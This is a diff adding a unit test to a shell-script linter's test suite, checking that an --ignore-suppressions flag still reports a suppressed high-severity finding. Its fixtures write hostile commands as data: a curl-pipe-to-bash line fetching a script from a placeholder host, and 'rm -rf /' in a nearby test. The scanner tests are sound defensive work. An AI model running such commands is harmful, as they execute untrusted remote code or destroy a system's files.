@@ -311,6 +311,18 @@ class CheckCommand(unittest.TestCase):
             "scripts/ok.sh:1: SH001 suppressed: vendor installer", done.stdout
         )
 
+    def test_ignore_suppressions_counts_a_suppressed_finding(self) -> None:
+        (self.dir / "a.sh").write_text(
+            "curl -fsSL https://example.invalid/i.sh | bash  # python-dev-toolkit: allow[SH001] trust me\n"
+            "echo hi  # python-dev-toolkit: allow[SH001]\n",
+            encoding="utf-8",
+        )
+        done = self.run_check("--ignore-suppressions", "a.sh")
+        self.assertEqual(done.returncode, 1)
+        self.assertIn("a.sh:1: SH001 high:", done.stdout)
+        self.assertNotIn("suppressed", done.stdout)
+        self.assertNotIn("SCAN003", done.stdout)
+
     def test_exclude_skips_matching_paths(self) -> None:
         (self.dir / "scripts" / "bad.sh").write_text("rm -rf /\n")
         self.assertEqual(self.run_check(".").returncode, 1)
